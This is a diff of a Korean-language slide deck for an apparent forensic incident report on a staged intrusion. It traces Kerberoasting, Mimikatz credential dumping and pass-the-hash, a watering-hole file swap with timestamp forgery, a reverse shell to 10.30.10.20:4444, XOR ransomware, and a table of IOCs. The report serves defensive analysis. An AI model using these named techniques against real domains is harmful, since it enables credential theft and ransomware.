-    <figure><img data-zoom src="../assets/report/3.6-rc4-service-ticket.png" style="--v:inset(36.5% 34% 0% 3%)" alt=""><figcaption>3.6 · SKY-DC01의 RC4 서비스 티켓 발급 (Security 4769)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image6.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.6 · Base64 변환·클립보드 복사 (PowerShell 4104)</figcaption></figure>
+   </div>
+  </div>
+  <p class="p03-src"><b>도구·로그</b>SKY-PC01 Sysmon·PowerShell 4104 로그(TRI-PC-001) · 이벤트 뷰어 · 시각 KST (보고서 3.6, 부록 D)</p>
+ </section>
+
+ <section class="slide p03 p03-col" data-title="분석 · 계정 탈취 ② Kerberoasting" data-key="p03-account2">
+  <div class="eyebrow">05 · Analysis · Step 6 · 3.6</div><h2 class="p03-h">계정 탈취 ② <em>Kerberoasting</em></h2>
+  <p class="p03-key">Invoke-Kerberoast로 svc_backup 서비스 티켓을 RC4로 발급받는다.</p>
+  <div class="p03-body p03-focus">
+   <div class="p03-facts">
+    <ol class="p03-ev">
+     <li><b>18:27:14</b><strong>Kerberoasting 스크립트 로드</strong>
+      <ul><li>10.30.10.20에서 Invoke-Kerberoast.ps1을 내려받아 메모리에서 바로 실행 (IEX)</li></ul></li>
+     <li class="f"><b>18:27:34</b><strong>Invoke-Kerberoast 실행</strong>
+      <ul><li>티켓을 Hashcat 형식으로 뽑아 tgs.txt에 저장</li></ul></li>
+     <li class="f"><b>18:27:35</b><strong>svc_backup RC4 티켓 발급</strong>
+      <ul><li>DC01이 EMP-014에게 svc_backup 티켓을 RC4(0x17)로 발급</li><li>요청 IP 10.20.20.10 = SKY-PC01</li><li>RC4 티켓은 오프라인 크랙이 쉬워 svc_backup 비밀번호 탈취로 이어진 것으로 판단</li><li>퇴사자 계정 EMP-011의 티켓도 함께 크랙됨</li></ul></li>
+    </ol>
+   </div>
+   <div class="p03-shots g3b">
+    <figure><img data-zoom src="../assets/fb2-image2.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.6 · Invoke-Kerberoast 스크립트 로드 기록 (이벤트 뷰어, PowerShell 4104)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image9.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.6 · Invoke-Kerberoast 실행 기록 (이벤트 뷰어, PowerShell 4104)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image4.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.6 · SKY-DC01의 RC4 서비스 티켓 발급 (Security 4769)</figcaption></figure>
+   </div>
+  </div>
+  <p class="p03-src"><b>도구·로그</b>SKY-PC01 PowerShell 4104 로그(TRI-PC-001) · SKY-DC01 Security 4769(TRI-DC-001) · 이벤트 뷰어 · 시각 KST (보고서 3.6, 부록 D)</p>
+ </section>
+
+ <section class="slide p03 p03-col" data-title="분석 · 계정 탈취 ③ 계정 전환과 Mimikatz" data-key="p03-account3">
+  <div class="eyebrow">05 · Analysis · Step 6 · 3.6</div><h2 class="p03-h">계정 탈취 ③ <em>계정 전환과 Mimikatz</em></h2>
+  <p class="p03-key">svc_backup 계정으로 전환해 Mimikatz로 Administrator 해시를 추출한다.</p>
+  <div class="p03-body p03-focus">
+   <div class="p03-facts">
+    <ol class="p03-ev">
+     <li><b>18:31:19</b><strong>svc_backup으로 계정 전환</strong>
+      <ul><li><b>18:31:19</b> runas로 svc_backup 전환 (비밀번호 입력 성공)</li><li><b>18:31:29</b> -Verb RunAs로 관리자 권한 요청 → <b>18:31:31</b> 관리자 cmd 생성</li></ul></li>
+     <li class="f"><b>18:33:41</b><strong>Mimikatz로 Administrator 해시 획득</strong>
+      <ul><li>PC01 · svc_backup 계정으로 Mimikatz 실행</li><li>sekurlsa::logonpasswords로 메모리에서 Administrator 해시 추출</li></ul></li>
+    </ol>
+   </div>
+   <div class="p03-shots g2">
+    <figure><img data-zoom src="../assets/fb2-image3.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.6 · svc_backup 계정 전환과 관리자 cmd 실행 (Timeline Explorer, Hayabusa·Sysmon)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.6-mimikatz-exec.png" style="--v:inset(0% 8.5% 0% 0%)" alt=""><figcaption>3.6 · Mimikatz 실행 기록 (이벤트 뷰어, Sysmon 1)</figcaption></figure>
    </div>
   </div>
-  <p class="p03-src"><b>도구·로그</b>SKY-PC01 Sysmon·PowerShell 4104 로그(TRI-PC-001) · SKY-DC01 Security 4769(TRI-DC-001) · Hayabusa · 이벤트 뷰어 · 시각 KST (보고서 3.6, 부록 D)</p>
+  <p class="p03-src"><b>도구·로그</b>SKY-PC01 Sysmon 로그(TRI-PC-001) · Hayabusa · Timeline Explorer · 이벤트 뷰어 · 시각 KST (보고서 3.6, 부록 D)</p>
  </section>
  <script>
  // .p03-focus 장 공통(위치와 장 수에 상관없음). ?all이면 모두 펼친다. 공통 넘김은 마지막 단계에서 ←를 누르면 바로 앞 장으로 가므로, 한 단계만 되돌린다.
  (()=>{if(new URLSearchParams(location.search).has('all'))document.documentElement.classList.add('p03-all');
-  const back=e=>{if(typeof S==='undefined'||!step||!S[i].querySelector('.p03-focus')||step!==frags(S[i]).length)return;e.preventDefault();e.stopImmediatePropagation();step--;show()};
+  const back=e=>{if(typeof S==='undefined'||!step||!S[i].querySelector('.p03-focus,.p03-capa')||step!==frags(S[i]).length)return;e.preventDefault();e.stopImmediatePropagation();step--;show()};
   addEventListener('keydown',e=>{if(['ArrowLeft','PageUp','Backspace'].includes(e.key))back(e)});
   document.addEventListener('click',e=>{if(e.clientX<innerWidth/3&&e.target.closest('#stage')&&!e.target.closest('[data-zoom]'))back(e)},true)})();
  </script>
@@ -615,14 +675,17 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
    <div class="p03-facts">
     <ol class="p03-ev">
      <li><b>18:34:54</b><strong>Administrator 해시로 Pass-the-Hash</strong>
-      <ul><li>PC01 · svc_backup 계정으로 Pass-the-Hash 명령(<code>sekurlsa::pth</code>)을 실행한 기록</li><li>Pass-the-Hash는 비밀번호 없이 NTLM 해시만으로 인증하는 기법이다.</li></ul></li>
+      <ul><li>PC01 · svc_backup 계정으로 Mimikatz <code>sekurlsa::pth</code> 실행</li><li>Pass-the-Hash는 비밀번호 없이 NTLM 해시만으로 인증하는 기법이다.</li></ul></li>
      <li class="f"><b>18:35:19</b><strong>SKY-DC01 Administrator 로그온</strong>
-      <ul><li>DC01 · Administrator 네트워크 로그온 (4624 유형 3) + 특수 권한 할당 (4672)</li><li>같은 로그온 ID로 기록</li></ul></li>
+      <ul><li>DC01 · PC01(10.20.20.10)에서 Administrator 네트워크 로그온</li><li>유형 3 · NTLM 인증, 로그온 ID 0xad889a</li></ul></li>
+     <li class="f"><b>18:35:19</b><strong>도메인 관리자 특수 권한 할당</strong>
+      <ul><li>DC01 · 같은 로그온 ID(0xad889a)에 관리자 특수 권한 할당</li><li>SeDebugPrivilege 등 도메인 관리자 권한 획득</li></ul></li>
     </ol>
    </div>
-   <div class="p03-shots g2">
-    <figure><img data-zoom src="../assets/report/3.7-pass-the-hash.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.7 · Mimikatz의 Administrator Pass-the-Hash 실행 기록 (이벤트 뷰어, Sysmon 이벤트 ID 1)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/3.7-administrator-logon.png" style="--v:inset(28.93% 20.04% 0% 3.2%)" alt=""><figcaption>3.7 · SKY-DC01의 Administrator 네트워크 로그온 기록 (이벤트 뷰어, Security 이벤트 ID 4624)</figcaption></figure>
+   <div class="p03-shots g3b">
+    <figure><img data-zoom src="../assets/report/3.7-pass-the-hash.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.7 · Mimikatz의 Administrator Pass-the-Hash 실행 기록 (이벤트 뷰어, Sysmon 1)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image1.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.7 · SKY-DC01의 Administrator 네트워크 로그온 기록 (이벤트 뷰어, Security 4624)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb2-image8.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.7 · 같은 로그온 ID의 특수 권한 할당 (이벤트 뷰어, Security 4672)</figcaption></figure>
    </div>
   </div>
   <p class="p03-src"><b>도구·로그</b>SKY-PC01 Sysmon 1·Security 4624(TRI-PC-001) · SKY-DC01 Security 4624·4672(TRI-DC-001) · Suricata(FW-001) · 이벤트 뷰어 · 시각 KST (3.7, 부록 D)</p>
@@ -631,22 +694,25 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
  <!-- 03-11 워터링 홀 (3.8) -->
  <section class="slide p03 p03-col" data-title="분석 · 워터링 홀" data-key="p03-watering">
   <div class="eyebrow">05 · Analysis · Step 7 · 3.8</div><h2 class="p03-h">워터링 홀: <em>다운로드 파일 교체</em></h2>
-  <p class="p03-key">공격자가 웹 서버의 다운로드 파일(skylogis_waybill_form.zip)을 악성 압축파일로 바꿔치기했고, 18:41:11에 사용자 1명이 내려받았다.</p>
+  <p class="p03-key">공격자가 웹 서버의 다운로드 파일(skylogis_waybill_form.zip)을 악성 압축파일로 교체했고, 18:41:11에 사용자 1명이 내려받았다.</p>
   <div class="p03-body p03-focus">
    <div class="p03-facts">
     <ol class="p03-ev">
-     <li><b>18:37:42~<br>18:38:34</b><strong>다운로드 파일 교체</strong>
-      <ul><li><b>18:02:19</b> 정찰 중 양식 원본(skylogis_waybill_form.zip) 내려받기</li><li><b>18:37:42</b> 웹 서버에 셸 재연결 (python3, pid 13742 → bash -i)</li><li><b>18:38:24</b> 원본 백업(.bak)</li><li><b>18:38:25</b> 10.30.10.20:8080에서 받은 파일로 교체 (부록 D)</li><li><b>18:38:34</b> <code>touch -r</code>로 수정 시각 위장</li></ul></li>
-     <li class="f"><b class="h">교체본</b><strong>바꿔치기한 압축파일</strong>
-      <ul><li><b>18:41:11</b> Windows Chrome 사용자 1명이 교체본 다운로드. 내려받은 PC는 점검 대상 (7.1)</li><li><b class="h">노출</b> 12/10 18:38 ~ 12/11 10:15 (5장)</li></ul></li>
+     <li><b>18:37:42</b><strong>웹 서버에 셸 재연결</strong>
+      <ul><li>웹 앱(PID 563)이 리버스 셸 재실행</li></ul></li>
+     <li class="f"><b>18:38:15~<br>18:38:34</b><strong>다운로드 파일 교체</strong>
+      <ul><li>10.30.10.20에서 받은 파일로 덮어쓰기</li><li><b>18:38:34</b> <code>touch -r</code>로 수정 시각 위장</li></ul></li>
+     <li class="f"><b class="h">교체본</b><strong>교체한 압축파일</strong>
+      <ul><li><b>18:41:11</b> Windows Chrome 사용자 1명 다운로드</li></ul></li>
     </ol>
    </div>
-   <div class="p03-shots g2">
+   <div class="p03-shots g3b">
+    <figure><img data-zoom src="../assets/fb3-shell-reconnect.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.8 · 리버스 셸 재연결 (Timeline Explorer, audit_exec.csv)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.8-file-replace-cmd.png" style="--v:inset(0% 0% 0% 3.9%)" alt=""><figcaption>3.8 · 웹 서버 audit 로그의 다운로드 파일 교체 명령 (/var/log/audit/audit.log)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/3.8-swapped-zip.png" style="--v:inset(64.29% 61.2% 0% 0%)" alt=""><figcaption>3.8 · 바꿔치기한 skylogis_waybill_form.zip의 이름이 같은 PDF 파일과 폴더 (7-Zip)</figcaption><p class="p03-ioc"><b>IOC</b>바꿔치기한 skylogis_waybill_form.zip SHA-256 <code>D0ADA8C9B9A31930B40D5C9AF0D26ABFBC78E2CC2A7DDD96361F4E860978A7EC</code></p></figure>
+    <figure><img data-zoom src="../assets/report/3.8-swapped-zip.png" style="--v:inset(64.29% 61.2% 0% 0%)" alt=""><figcaption>3.8 · 교체한 skylogis_waybill_form.zip의 이름이 같은 PDF 파일과 폴더 (7-Zip)</figcaption><p class="p03-ioc"><b>IOC</b>교체한 skylogis_waybill_form.zip SHA-256 <code>D0ADA8C9B9A31930B40D5C9AF0D26ABFBC78E2CC2A7DDD96361F4E860978A7EC</code></p></figure>
    </div>
   </div>
-  <p class="p03-src"><b>도구·로그</b>웹 서버 audit 로그(/var/log/audit/audit.log) · nginx 접근 로그 · ALB 접근 로그(AWS-006) · 7-Zip · 시각 KST (3.8)</p>
+  <p class="p03-src"><b>도구·로그</b>웹 서버 audit 로그(/var/log/audit/audit.log) · nginx 접근 로그 · ALB 접근 로그(AWS-006) · Timeline Explorer · 7-Zip · 시각 KST (3.8)</p>
  </section>
 
  <!-- 03-12 파일 암호화 (3.9) -->
@@ -671,7 +737,7 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
    </div>
    <div class="p03-shots g3b">
     <figure><img data-zoom src="../assets/report/3.9-encrypt-cmd.png" style="--v:inset(34.72% 4.4% 0% 3.18%)" alt=""><figcaption>3.9 · svc_backup 세션의 암호화 명령 (이벤트 뷰어, Sysmon 이벤트 ID 1)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/3.9-net-view-ping.png" style="--v:inset(0% 0% 0% 29.4%)" alt=""><figcaption>3.9 · 공유 폴더 탐색(net view)과 ping 스윕 실행 기록 (Timeline Explorer, Sysmon)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb3-net-view-ping.png" style="--v:inset(0% 0% 0% 0%)" alt=""><figcaption>3.9 · 공유 폴더 탐색(net view)과 ping 스윕 실행 기록 (Timeline Explorer, Sysmon)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.9-csc-compile.png" style="--v:inset(0% 0% 0% 6.4%)" alt=""><figcaption>3.9 · csc.exe로 skylock.exe를 컴파일한 기록 (이벤트 뷰어, Sysmon 이벤트 ID 1)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.9-skylock-exec.png" style="--v:inset(39.8% 29.2% 0% 6.6%)" alt=""><figcaption>3.9 · skylock.exe 실행 기록 (이벤트 뷰어, Sysmon 이벤트 ID 1)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/3.9-skylock-files.png" style="--v:inset(11.6% 16.7% 21.9% 23.8%)" alt=""><figcaption>3.9 · 결산 폴더의 .SKYLOCK 파일 59개 ($MFT, 시각은 UTC · 09:48:23 = KST 18:48:23)</figcaption></figure>
@@ -683,18 +749,18 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
  <!-- 8 분석: 타임라인 (부록 D) -->
  <section class="slide p03" data-title="분석 · 타임라인" data-key="p03-timeline">
   <div class="eyebrow">05 · Analysis · KST · 부록 D</div><h2 class="p03-h">공격 <em>타임라인</em></h2>
-  <p class="p03-key">2026-12-10 18:02:01 정찰부터 18:50:12 RDP 종료까지, 호스트별 행동을 한 표에 정리했다.</p>
+  <p class="p03-key">2026-12-10 18:02:01 정찰부터 18:50:12 RDP 종료까지, 호스트별 행위를 한 표에 정리했다.</p>
   <div class="board p03-board">
    <div class="hd"><div>TIME</div><div>HOST</div><div>EVENT</div><div style="text-align:center">STATUS</div></div>
    <div class="row" style="animation-delay:.05s"><div class="t">18:02:01</div><div class="h">WEB</div><div>공격자 사이트 정찰 (ALB 접근 로그)</div><div class="st">RECON</div></div>
-   <div class="row" style="animation-delay:.1s"><div class="t">18:04:31</div><div class="h">WEB</div><div>JNDI 문자열 요청, 서버 실행 기록 없음 (실패)</div><div class="st">FAIL</div></div>
-   <div class="row" style="animation-delay:.15s"><div class="t">18:05:33</div><div class="h">WEB</div><div>java → python3 → bash 리버스 셸 (10.30.10.20:4444)</div><div class="st r">BREACH</div></div>
-   <div class="row" style="animation-delay:.2s"><div class="t">18:07:04</div><div class="h">WEB→DB01</div><div>webapp_user로 partners · employees 조회</div><div class="st">ACCESS</div></div>
-   <div class="row" style="animation-delay:.25s"><div class="t">18:11:04</div><div class="h">DC01</div><div>사칭 메일 인증 없이 접수 (hMailServer)</div><div class="st">PHISH</div></div>
-   <div class="row" style="animation-delay:.3s"><div class="t">18:11:54</div><div class="h">PC01</div><div>WinRAR 전개 후 LiOUGKWO.exe 실행</div><div class="st r">EXEC</div></div>
-   <div class="row" style="animation-delay:.35s"><div class="t">18:15:57</div><div class="h">PC01</div><div>10.30.10.20이 RDP로 EMP-014 세션을 넘겨받음</div><div class="st">RDP</div></div>
-   <div class="row" style="animation-delay:.4s"><div class="t">18:21:04</div><div class="h">PC01</div><div>SharpHound 결과 zip Base64 → 클립보드 복사</div><div class="st r">EXFIL</div></div>
-   <div class="row" style="animation-delay:.45s"><div class="t">18:27:35</div><div class="h">DC01</div><div>서비스 티켓 3건 요청 (Kerberoasting)</div><div class="st r">CRED</div></div>
+   <div class="row" style="animation-delay:.1s"><div class="t">18:05:33</div><div class="h">WEB</div><div>java → python3 → bash 리버스 셸 (10.30.10.20:4444)</div><div class="st r">BREACH</div></div>
+   <div class="row" style="animation-delay:.15s"><div class="t">18:07:04</div><div class="h">WEB→DB01</div><div>webapp_user로 partners · employees 조회</div><div class="st">ACCESS</div></div>
+   <div class="row" style="animation-delay:.2s"><div class="t">18:11:04</div><div class="h">DC01</div><div>피싱 메일 인증 없이 접수 (hMailServer)</div><div class="st">PHISH</div></div>
+   <div class="row" style="animation-delay:.25s"><div class="t">18:11:54</div><div class="h">PC01</div><div>WinRAR 전개 후 LiOUGKWO.exe 실행</div><div class="st r">EXEC</div></div>
+   <div class="row" style="animation-delay:.3s"><div class="t">18:15:57</div><div class="h">PC01</div><div>10.30.10.20이 RDP로 EMP-014 세션을 넘겨받음</div><div class="st">RDP</div></div>
+   <div class="row" style="animation-delay:.35s"><div class="t">18:21:04</div><div class="h">PC01</div><div>SharpHound 결과 zip Base64 → 클립보드 복사</div><div class="st r">EXFIL</div></div>
+   <div class="row" style="animation-delay:.4s"><div class="t">18:27:35</div><div class="h">DC01</div><div>서비스 티켓 3건 요청 (Kerberoasting)</div><div class="st r">CRED</div></div>
+   <div class="row" style="animation-delay:.45s"><div class="t">18:33:41</div><div class="h">PC01</div><div>svc_backup으로 Mimikatz 실행, Administrator 해시 추출</div><div class="st r">CRED</div></div>
    <div class="row" style="animation-delay:.5s"><div class="t">18:35:19</div><div class="h">DC01</div><div>Administrator 네트워크 로그온 + 4672 특수 권한</div><div class="st r">ADMIN</div></div>
    <div class="row" style="animation-delay:.55s"><div class="t">18:38:25</div><div class="h">WEB</div><div>다운로드 파일 교체 (touch -r 위장 18:38:34)</div><div class="st r">TAMPER</div></div>
    <div class="row" style="animation-delay:.6s"><div class="t">18:42:42</div><div class="h">PC01→DC01</div><div>PowerShell XOR(0x5B)로 Finance 파일 1개 암호화</div><div class="st r">RANSOM</div></div>
@@ -725,8 +791,9 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
     <figure><img data-zoom src="../assets/report/4.1-pestudio-strings.png" alt=""><figcaption>4.1 · 랜섬노트 문구·대상 경로 문자열 (PEStudio)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/4.1-yara-scan.png" alt=""><figcaption>4.1 · 랜섬노트 문자열 YARA 룰의 Windows 수집본 검사 결과: 21건 탐지 (YARA)</figcaption></figure>
    </div>
+   <div class="p03-shots p03-capa f"><figure><img data-zoom src="../assets/fb3-capa.png" alt=""><figcaption>4.1 · skylock.exe의 기능 탐지 결과 (capa)</figcaption></figure></div>
   </div>
-  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · PEStudio · dnSpy · YARA · 수집본 SKY-PC01(TRI-PC-001)</p>
+  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · PEStudio · dnSpy · YARA · capa · 수집본 SKY-PC01(TRI-PC-001)</p>
  </section>
 
  <!-- 03-15 악성코드 ② LiOUGKWO.exe (4.2) -->
@@ -739,17 +806,18 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
     <div class="body"><div class="w"><small>TYPE</small><b>리버스 셸 · PE64 (MSVC 19.44)</b></div>
      <div class="w"><small>DIE</small><b>엔트로피 1.36 · 패킹 없음</b></div>
      <div class="w"><small>C2</small><b>10.30.10.20:4444 TCP 연결, cmd 입출력 주고받기</b></div>
-     <div class="w"><small>구조</small><b>EP가 쓰기·실행이 모두 가능한 섹션(.wjsv)에 있고, 임포트는 VirtualProtect 하나뿐. .text 섹션의 템플릿 함수(sub_140001000)는 호출되는 곳이 없어 실행되지 않는다</b></div>
-     <div class="w"><small>KST</small><b>18:11:54 실행 · 18:11:56 연결 · 18:37:34 비정상 종료 (WER AppCrash)</b></div>
+     <div class="w"><small>구조</small><b>셸코드 섹션(.wjsv, RWX)에서 시작</b></div>
+     <div class="w"><small>KST</small><b>18:11:54 실행 · 18:11:56 10.30.10.20:4444 연결</b></div>
+     <div class="w"><small>유입</small><b style="word-break:keep-all">CVE-2023-38831(WinRAR 6.22) 압축파일의 report.pdf .cmd가 실행 (3.4)</b></div>
      <div class="w"><small>FOUND</small><b class="c">SKY-PC01 C:\Users\EMP-014\AppData\Local\Temp\Rar$DIa2992.5027\LiOUGKWO.exe</b></div>
      <div class="w s"><small>SHA-256</small><b class="c">6C23CCD91F019E694505E0703222E12F7A530CA09C90F4EA410EB200BAFF12DC</b></div></div></div>
    <div class="p03-shots g2" style="grid-template-rows:1.6fr 1fr 1fr">
-    <figure><img data-zoom src="../assets/report/4.2-die-sections.png" alt=""><figcaption>4.2 · 섹션 구조와 임포트 (DIE)</figcaption></figure>
+    <figure><img data-zoom src="../assets/report/4.2-die-sections.png" alt=""><figcaption>4.2 · 컴파일러 정보와 .wjsv 쓰기·실행 섹션 경고 (DIE)</figcaption></figure>
+    <figure><img data-zoom src="../assets/fb3-report-cmd.png" alt=""><figcaption>4.2 · LiOUGKWO.exe를 실행하는 report.pdf .cmd 내용 (PowerShell)</figcaption></figure>
     <figure><img data-zoom src="../assets/report/4.2-ida-socket.png" alt=""><figcaption>4.2 · 셸코드의 소켓 생성과 10.30.10.20:4444 접속 (IDA Pro)</figcaption></figure>
-    <figure><img data-zoom src="../assets/report/4.2-ida-cmd.png" alt=""><figcaption>4.2 · 셸코드의 cmd 실행 (IDA Pro)</figcaption></figure>
    </div>
   </div>
-  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · IDA Pro · 수집본 SKY-PC01(TRI-PC-001) · 주요 기능: 소켓을 connect한 뒤 그 소켓을 입출력으로 cmd를 창 없이 실행</p>
+  <p class="p03-src"><b>도구 (정적 분석)</b>DIE · IDA Pro · PowerShell · 수집본 SKY-PC01(TRI-PC-001)</p>
  </section>
 
  <!-- 03-16 IOC (부록 A) -->
@@ -757,21 +825,19 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
   <div class="eyebrow">05 · Analysis · IOC · 부록 A</div><h2 class="p03-h">침해 <em>지표</em> (IOC)</h2>
   <p class="p03-key">공격자 서버 10.30.10.20, 악성 파일의 해시와 경로, 랜섬노트 연락처가 IOC다.</p>
   <table class="p03-tbl" style="font-size:12px">
-   <colgroup><col style="width:76px"><col style="width:462px"><col><col style="width:176px"></colgroup>
+   <colgroup><col style="width:76px"><col><col style="width:450px"><col style="width:170px"></colgroup>
    <tr><th>유형</th><th>값</th><th>설명</th><th>근거</th></tr>
-   <tr><td class="t">IP</td><td class="m">112.218.95.58</td><td>회사 출구 IP(NAT). 공격 요청도 이 IP로 들어오나 직원 정상 요청과 같은 IP라 단독 지표·차단 대상으로 쓰지 않는다</td><td class="s">AWS-006</td></tr>
-   <tr><td class="t">IP</td><td class="m">10.30.10.20</td><td>공격자 서버. LDAP 1389, 리버스 셸 4444, 도구 배포 HTTP 8080, 첨부파일 배포 HTTP 8888, RDP 출발지</td><td class="s">TRI-PC-001, AWS-002, DSK-AWS-001, FW-001</td></tr>
-   <tr><td class="t">도메인</td><td class="m">skylockqz3g7bvyp4lrejoi5e6mncge3rk7p2wbdqy.onion</td><td>랜섬노트 연락 도메인</td><td class="s">TRI-PC-001, TRI-FS-002</td></tr>
-   <tr><td class="t">이메일</td><td class="m">skylock.decrypt@tutamail.com</td><td>랜섬노트 연락 이메일</td><td class="s">TRI-PC-001, TRI-FS-002</td></tr>
-   <tr><td class="t">SHA-256</td><td class="m">A4C36B4DA03F86FAE3B23719494504E8B03B606DA5C5848F39D3F7491C21FE77</td><td>skylock.exe</td><td class="s">TRI-PC-001</td></tr>
-   <tr><td class="t">SHA-256</td><td class="m">6C23CCD91F019E694505E0703222E12F7A530CA09C90F4EA410EB200BAFF12DC</td><td>LiOUGKWO.exe</td><td class="s">TRI-PC-001</td></tr>
-   <tr><td class="t">SHA-256</td><td class="m">40AC683CFB5ACF54F86A2D9D0A52F97D0CF4C7D7C5F765C40FA80C181FFD115D</td><td>12월 결산 제출 문서.zip</td><td class="s">TRI-PC-001, DSK-AWS-001</td></tr>
-   <tr><td class="t">경로</td><td class="m">C:\Users\EMP-014\AppData\Local\Temp\Rar$DIa2992.5027\LiOUGKWO.exe</td><td>악성 압축파일이 풀린 폴더의 리버스 셸 페이로드</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">IP</td><td class="m">10.30.10.20</td><td>공격자 서버 (LDAP 1389, 셸 4444, 도구 배포 8080·8888, RDP)</td><td class="s">TRI-PC-001 외 3건</td></tr>
+   <tr><td class="t">연락처</td><td class="m">skylockqz3g7bvyp4lrejoi5e6mncge3rk7p2wbdqy.onion<br>skylock.decrypt@tutamail.com</td><td>랜섬노트 연락 도메인·이메일</td><td class="s">TRI-PC-001, TRI-FS-002</td></tr>
+   <tr><td class="t">파일명</td><td class="m">skylock.exe</td><td class="m">A4C36B4DA03F86FAE3B23719494504E8B03B606DA5C5848F39D3F7491C21FE77</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">파일명</td><td class="m">LiOUGKWO.exe</td><td class="m">6C23CCD91F019E694505E0703222E12F7A530CA09C90F4EA410EB200BAFF12DC</td><td class="s">TRI-PC-001</td></tr>
+   <tr><td class="t">파일명</td><td class="m">12월 결산 제출 문서.zip</td><td class="m">40AC683CFB5ACF54F86A2D9D0A52F97D0CF4C7D7C5F765C40FA80C181FFD115D</td><td class="s">TRI-PC-001, DSK-AWS-001</td></tr>
+   <tr><td class="t">파일명</td><td class="m">skylogis_waybill_form.zip (교체본)</td><td class="m">D0ADA8C9B9A31930B40D5C9AF0D26ABFBC78E2CC2A7DDD96361F4E860978A7EC</td><td class="s">DSK-AWS-001</td></tr>
+   <tr><td class="t">파일명</td><td class="m">*.SKYLOCK, README_SKYLOCK.txt</td><td>암호화된 파일과 랜섬노트</td><td class="s">TRI-FS-002, TRI-DC-001</td></tr>
+   <tr><td class="t">경로</td><td class="m">C:\Users\EMP-014\AppData\Local\Temp\Rar$DIa2992.5027\LiOUGKWO.exe</td><td>리버스 셸 페이로드</td><td class="s">TRI-PC-001</td></tr>
    <tr><td class="t">경로</td><td class="m">C:\Users\Public\mimikatz.exe</td><td>자격증명 덤프 도구</td><td class="s">TRI-PC-001</td></tr>
    <tr><td class="t">경로</td><td class="m">C:\Users\EMP-014\AppData\Local\Temp\SharpHound.exe</td><td>도메인 정보 수집 도구</td><td class="s">TRI-PC-001</td></tr>
    <tr><td class="t">경로</td><td class="m">C:\Users\svc_backup\AppData\Local\Temp\skylock.cs, skylock.exe</td><td>랜섬웨어 소스와 컴파일 결과</td><td class="s">TRI-PC-001</td></tr>
-   <tr><td class="t">파일명</td><td class="m">*.SKYLOCK, README_SKYLOCK.txt</td><td>암호화된 파일과 랜섬노트</td><td class="s">TRI-FS-002, TRI-DC-001</td></tr>
-   <tr><td class="t">SHA-256</td><td class="m">D0ADA8C9B9A31930B40D5C9AF0D26ABFBC78E2CC2A7DDD96361F4E860978A7EC</td><td>바꿔치기한 웹 다운로드 파일 skylogis_waybill_form.zip</td><td class="s">DSK-AWS-001</td></tr>
    <tr><td class="t">경로</td><td class="m">/tmp/swaks, /tmp/settlement.zip (skylogis-web-ec2)</td><td>웹 서버의 메일 발송 도구와 첨부파일</td><td class="s">DSK-AWS-001</td></tr>
   </table>
  </section>
@@ -779,22 +845,22 @@ html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:no
  <!-- 10 영향 (5장) -->
  <section class="slide p03" data-title="분석 · 영향" data-key="p03-impact">
   <div class="eyebrow">05 · Analysis · Impact · 5장</div><h2 class="p03-h">피해 <em>범위</em></h2>
-  <p class="p03-key">암호화된 101개 파일은 같은 XOR 키로 복구할 수 있고, 거래처·직원 정보와 AD 도메인 정보 두 갈래가 반출됐다.</p>
+  <p class="p03-key">업무 파일 101개가 암호화되고, 거래처·직원 정보와 AD 도메인 정보가 탈취됐다.</p>
   <div class="grid p03-imp" style="grid-template-columns:1.5fr 1fr">
    <div class="grid" style="gap:14px">
-    <div class="card bars f"><div class="k">암호화 파일 101개 · .SKYLOCK · XOR 키 0x5B로 복구 가능</div>
+    <div class="card bars f"><div class="k">암호화 파일 101개 · .SKYLOCK</div>
      <div class="b">SKY-PC01<div class="tr"><div class="fill" data-w="58.4"></div></div><span>59</span></div>
      <div class="b">SKY-FS01<div class="tr"><div class="fill" data-w="40.6"></div></div><span>41</span></div>
      <div class="b">SKY-DC01<div class="tr"><div class="fill" data-w="1"></div></div><span>1</span></div>
     </div>
     <div class="card f"><div class="k">피해 시스템 5대 · 복구</div>
